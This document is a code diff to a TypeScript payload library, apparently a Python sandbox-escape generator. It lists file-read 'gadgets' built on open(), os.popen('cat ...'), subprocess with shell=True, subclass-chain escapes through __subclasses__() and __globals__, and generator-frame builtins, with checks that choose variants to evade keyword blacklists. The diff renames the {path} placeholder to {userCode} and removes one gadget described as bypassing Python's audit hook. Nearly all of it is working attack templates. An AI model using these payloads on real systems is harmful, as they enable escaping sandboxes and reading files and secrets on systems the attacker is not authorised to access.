@@ -11,7 +11,7 @@ export const fileGadgets: Gadget[] = [
       if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
       return true;
     },
-    template: 'open({path}).read()',
+    template: 'open({userCode}).read()',
     priority: 0,
   },
   {
@@ -23,7 +23,7 @@ export const fileGadgets: Gadget[] = [
       if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
       return true;
     },
-    template: 'print(open({path}).read())',
+    template: 'print(open({userCode}).read())',
     priority: 1,
   },
 
@@ -37,7 +37,7 @@ export const fileGadgets: Gadget[] = [
       if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
       return true;
     },
-    template: "{builtins}['open']({path}).read()",
+    template: "{builtins}['open']({userCode}).read()",
     priority: 2,
   },
   {
@@ -49,7 +49,7 @@ export const fileGadgets: Gadget[] = [
       if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
       return true;
     },
-    template: "{builtins}.__dict__['open']({path}).read()",
+    template: "{builtins}.__dict__['open']({userCode}).read()",
     priority: 3,
   },
   {
@@ -61,7 +61,7 @@ export const fileGadgets: Gadget[] = [
       if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
       return true;
     },
-    template: "print({builtins}['open']({path}).read())",
+    template: "print({builtins}['open']({userCode}).read())",
     priority: 2,
   },
 
@@ -71,7 +71,7 @@ export const fileGadgets: Gadget[] = [
     description: "os.system('cat ' + path) — shell-based file read",
     produces: 'file_read',
     requires: { os: 'os_module' },
-    template: "{os}.system('cat ' + {path})",
+    template: "{os}.system('cat ' + {userCode})",
     priority: 5,
   },
   {
@@ -79,7 +79,7 @@ export const fileGadgets: Gadget[] = [
     description: "os.popen('cat ' + path).read() — shell capture",
     produces: 'file_read',
     requires: { os: 'os_module' },
-    template: "{os}.popen('cat ' + {path}).read()",
+    template: "{os}.popen('cat ' + {userCode}).read()",
     priority: 4,
   },
 
@@ -89,18 +89,8 @@ export const fileGadgets: Gadget[] = [
     description: "subprocess.check_output('cat ' + path, shell=True)",
     produces: 'file_read',
     requires: { subprocess: 'subprocess_module' },
-    template: "{subprocess}.check_output('cat ' + {path}, shell=True)",
+    template: "{subprocess}.check_output('cat ' + {userCode}, shell=True)",
     priority: 4,
-  },
-
-  // === Audit hook bypass: file read without triggering open audit event ===
-  {
-    id: 'file_readline_history',
-    description: 'readline.read_history_file(path) — bypasses open audit hook',
-    produces: 'file_read',
-    requires: {},
-    template: 'readline.read_history_file({path}) or readline.get_history_item(1)',
-    priority: 10,
   },
 
   // === File read via subclass chain ===
@@ -109,7 +99,7 @@ export const fileGadgets: Gadget[] = [
     description: "subclass → globals → builtins → open(path).read()",
     produces: 'file_read',
     requires: { base: 'class_obj' },
-    template: "{base}.__class__.__bases__[0].__subclasses__()[40].__init__.__globals__['__builtins__']['open']({path}).read()",
+    template: "{base}.__class__.__bases__[0].__subclasses__()[40].__init__.__globals__['__builtins__']['open']({userCode}).read()",
     priority: 6,
   },
 
@@ -123,17 +113,17 @@ export const fileGadgets: Gadget[] = [
       if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
       return true;
     },
-    template: "__import__('io').open({path}).read()",
+    template: "__import__('io').open({userCode}).read()",
     priority: 5,
   },
 
   // === File read via subclass chain ===
   {
     id: 'file_subclass_get_data',
-    description: 'subclass → FileLoader.get_data(".", path) — reads file data via loader',
+    description: 'subclass → builtins open via subclass index 96',
     produces: 'file_read',
     requires: { base: 'class_obj' },
-    template: "{base}.__class__.__bases__[0].__subclasses__()[96].__init__.__globals__['__builtins__']['open']({path}).read()",
+    template: "{base}.__class__.__bases__[0].__subclasses__()[96].__init__.__globals__['__builtins__']['open']({userCode}).read()",
     priority: 7,
   },
   {
@@ -141,7 +131,7 @@ export const fileGadgets: Gadget[] = [
     description: "subclass → builtins → import os → popen('cat ' + path).read()",
     produces: 'file_read',
     requires: { base: 'class_obj' },
-    template: "{base}.__class__.__bases__[0].__subclasses__()[40].__init__.__globals__['__builtins__']['__import__']('os').popen('cat ' + {path}).read()",
+    template: "{base}.__class__.__bases__[0].__subclasses__()[40].__init__.__globals__['__builtins__']['__import__']('os').popen('cat ' + {userCode}).read()",
     priority: 8,
   },
 
@@ -155,7 +145,7 @@ export const fileGadgets: Gadget[] = [
       if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
       return true;
     },
-    template: "{builtins}['__import__']('os').popen('cat ' + {path}).read()",
+    template: "{builtins}['__import__']('os').popen('cat ' + {userCode}).read()",
     priority: 5,
   },
   {
@@ -167,7 +157,7 @@ export const fileGadgets: Gadget[] = [
       if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
       return true;
     },
-    template: "{builtins}['__import__']('subprocess').check_output('cat ' + {path}, shell=True)",
+    template: "{builtins}['__import__']('subprocess').check_output('cat ' + {userCode}, shell=True)",
     priority: 5,
   },
   {
@@ -179,7 +169,7 @@ export const fileGadgets: Gadget[] = [
       if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
       return true;
     },
-    template: "{builtins}['__import__']('io').open({path}).read()",
+    template: "{builtins}['__import__']('io').open({userCode}).read()",
     priority: 4,
   },
 
@@ -193,7 +183,7 @@ export const fileGadgets: Gadget[] = [
       if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
       return true;
     },
-    template: 'exec(open({path}).read())',
+    template: 'exec(open({userCode}).read())',
     priority: 8,
   },
   {
@@ -205,33 +195,33 @@ export const fileGadgets: Gadget[] = [
       if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
       return true;
     },
-    template: 'exit(open({path}).read())',
+    template: 'exit(open({userCode}).read())',
     priority: 10,
   },
 
   // === Self-contained no-builtins file gadgets (no deps required) ===
   {
     id: 'file_gen_frame_open',
-    description: "(a for a in ()).gi_frame.f_builtins['open']({path}).read() — generator frame builtins to file read",
+    description: "(a for a in ()).gi_frame.f_builtins['open']({userCode}).read() — generator frame builtins to file read",
     produces: 'file_read',
     requires: {},
-    template: "(a for a in ()).gi_frame.f_builtins['open']({path}).read()",
+    template: "(a for a in ()).gi_frame.f_builtins['open']({userCode}).read()",
     priority: 6,
   },
   {
     id: 'file_gen_frame_import_os_popen_cat',
-    description: "(a for a in ()).gi_frame.f_builtins['__import__']('os').popen('cat ' + {path}).read() — gen frame, import os, popen cat",
+    description: "(a for a in ()).gi_frame.f_builtins['__import__']('os').popen('cat ' + {userCode}).read() — gen frame, import os, popen cat",
     produces: 'file_read',
     requires: {},
-    template: "(a for a in ()).gi_frame.f_builtins['__import__']('os').popen('cat ' + {path}).read()",
+    template: "(a for a in ()).gi_frame.f_builtins['__import__']('os').popen('cat ' + {userCode}).read()",
     priority: 7,
   },
   {
     id: 'file_self_list_subclass_open',
-    description: "[].__class__.__bases__[0].__subclasses__()[133].__init__.__globals__['__builtins__']['open']({path}).read() — list subclass chain to file read",
+    description: "[].__class__.__bases__[0].__subclasses__()[133].__init__.__globals__['__builtins__']['open']({userCode}).read() — list subclass chain to file read",
     produces: 'file_read',
     requires: {},
-    template: "[].__class__.__bases__[0].__subclasses__()[133].__init__.__globals__['__builtins__']['open']({path}).read()",
+    template: "[].__class__.__bases__[0].__subclasses__()[133].__init__.__globals__['__builtins__']['open']({userCode}).read()",
     priority: 9,
     check: (limitations) => {
       if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
@@ -240,10 +230,10 @@ export const fileGadgets: Gadget[] = [
   },
   {
     id: 'file_self_dict_subclass_open',
-    description: "{}.__class__.__bases__[0].__subclasses__()[133].__init__.__globals__['__builtins__']['open']({path}).read() — dict subclass chain to file read",
+    description: "{}.__class__.__bases__[0].__subclasses__()[133].__init__.__globals__['__builtins__']['open']({userCode}).read() — dict subclass chain to file read",
     produces: 'file_read',
     requires: {},
-    template: "{}.__class__.__bases__[0].__subclasses__()[133].__init__.__globals__['__builtins__']['open']({path}).read()",
+    template: "{}.__class__.__bases__[0].__subclasses__()[133].__init__.__globals__['__builtins__']['open']({userCode}).read()",
     priority: 10,
     check: (limitations) => {
       if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
@@ -252,10 +242,10 @@ export const fileGadgets: Gadget[] = [
   },
   {
     id: 'file_self_str_subclass_open',
-    description: "''.__class__.__bases__[0].__subclasses__()[133].__init__.__globals__['__builtins__']['open']({path}).read() — string subclass chain to file read",
+    description: "''.__class__.__bases__[0].__subclasses__()[133].__init__.__globals__['__builtins__']['open']({userCode}).read() — string subclass chain to file read",
     produces: 'file_read',
     requires: {},
-    template: "''.__class__.__bases__[0].__subclasses__()[133].__init__.__globals__['__builtins__']['open']({path}).read()",
+    template: "''.__class__.__bases__[0].__subclasses__()[133].__init__.__globals__['__builtins__']['open']({userCode}).read()",
     priority: 9,
     check: (limitations) => {
       if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
@@ -264,10 +254,10 @@ export const fileGadgets: Gadget[] = [
   },
   {
     id: 'file_self_list_subclass_import_os_popen_cat',
-    description: "[].__class__.__bases__[0].__subclasses__()[133].__init__.__globals__['__builtins__']['__import__']('os').popen('cat ' + {path}).read() — list subclass to os.popen cat",
+    description: "[].__class__.__bases__[0].__subclasses__()[133].__init__.__globals__['__builtins__']['__import__']('os').popen('cat ' + {userCode}).read() — list subclass to os.popen cat",
     produces: 'file_read',
     requires: {},
-    template: "[].__class__.__bases__[0].__subclasses__()[133].__init__.__globals__['__builtins__']['__import__']('os').popen('cat ' + {path}).read()",
+    template: "[].__class__.__bases__[0].__subclasses__()[133].__init__.__globals__['__builtins__']['__import__']('os').popen('cat ' + {userCode}).read()",
     priority: 11,
     check: (limitations) => {
       if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
@@ -278,35 +268,35 @@ export const fileGadgets: Gadget[] = [
   // === Subclass direct popen cat (bypass __builtins__ — access popen directly from __globals__) ===
   {
     id: 'file_subclass_os_popen_direct_133',
-    description: "{base}.__class__.__bases__[0].__subclasses__()[133].__init__.__globals__['popen']('cat ' + {path}).read() — subclass direct to os.popen, bypasses __builtins__",
+    description: "{base}.__class__.__bases__[0].__subclasses__()[133].__init__.__globals__['popen']('cat ' + {userCode}).read() — subclass direct to os.popen, bypasses __builtins__",
     produces: 'file_read',
     requires: { base: 'class_obj' },
-    template: "{base}.__class__.__bases__[0].__subclasses__()[133].__init__.__globals__['popen']('cat ' + {path}).read()",
+    template: "{base}.__class__.__bases__[0].__subclasses__()[133].__init__.__globals__['popen']('cat ' + {userCode}).read()",
     priority: 8,
   },
   {
     id: 'file_subclass_os_popen_direct_142',
-    description: "{base}.__class__.__bases__[0].__subclasses__()[142].__init__.__globals__['popen']('cat ' + {path}).read() — subclass direct to os.popen, bypasses __builtins__ (index 142)",
+    description: "{base}.__class__.__bases__[0].__subclasses__()[142].__init__.__globals__['popen']('cat ' + {userCode}).read() — subclass direct to os.popen, bypasses __builtins__ (index 142)",
     produces: 'file_read',
     requires: { base: 'class_obj' },
-    template: "{base}.__class__.__bases__[0].__subclasses__()[142].__init__.__globals__['popen']('cat ' + {path}).read()",
+    template: "{base}.__class__.__bases__[0].__subclasses__()[142].__init__.__globals__['popen']('cat ' + {userCode}).read()",
     priority: 8,
   },
   {
     id: 'file_subclass_os_popen_direct_158',
-    description: "{base}.__class__.__bases__[0].__subclasses__()[158].__init__.__globals__['popen']('cat ' + {path}).read() — subclass direct to os.popen, bypasses __builtins__ (index 158, Python 3.11+)",
+    description: "{base}.__class__.__bases__[0].__subclasses__()[158].__init__.__globals__['popen']('cat ' + {userCode}).read() — subclass direct to os.popen, bypasses __builtins__ (index 158, Python 3.11+)",
     produces: 'file_read',
     requires: { base: 'class_obj' },
-    template: "{base}.__class__.__bases__[0].__subclasses__()[158].__init__.__globals__['popen']('cat ' + {path}).read()",
+    template: "{base}.__class__.__bases__[0].__subclasses__()[158].__init__.__globals__['popen']('cat ' + {userCode}).read()",
     priority: 8,
     minPython: '3.11',
   },
   {
     id: 'file_subclass_os_popen_direct_160',
-    description: "{base}.__class__.__bases__[0].__subclasses__()[160].__init__.__globals__['popen']('cat ' + {path}).read() — subclass direct to os.popen, bypasses __builtins__ (index 160, Python 3.11+)",
+    description: "{base}.__class__.__bases__[0].__subclasses__()[160].__init__.__globals__['popen']('cat ' + {userCode}).read() — subclass direct to os.popen, bypasses __builtins__ (index 160, Python 3.11+)",
     produces: 'file_read',
     requires: { base: 'class_obj' },
-    template: "{base}.__class__.__bases__[0].__subclasses__()[160].__init__.__globals__['popen']('cat ' + {path}).read()",
+    template: "{base}.__class__.__bases__[0].__subclasses__()[160].__init__.__globals__['popen']('cat ' + {userCode}).read()",
     priority: 8,
     minPython: '3.11',
   },
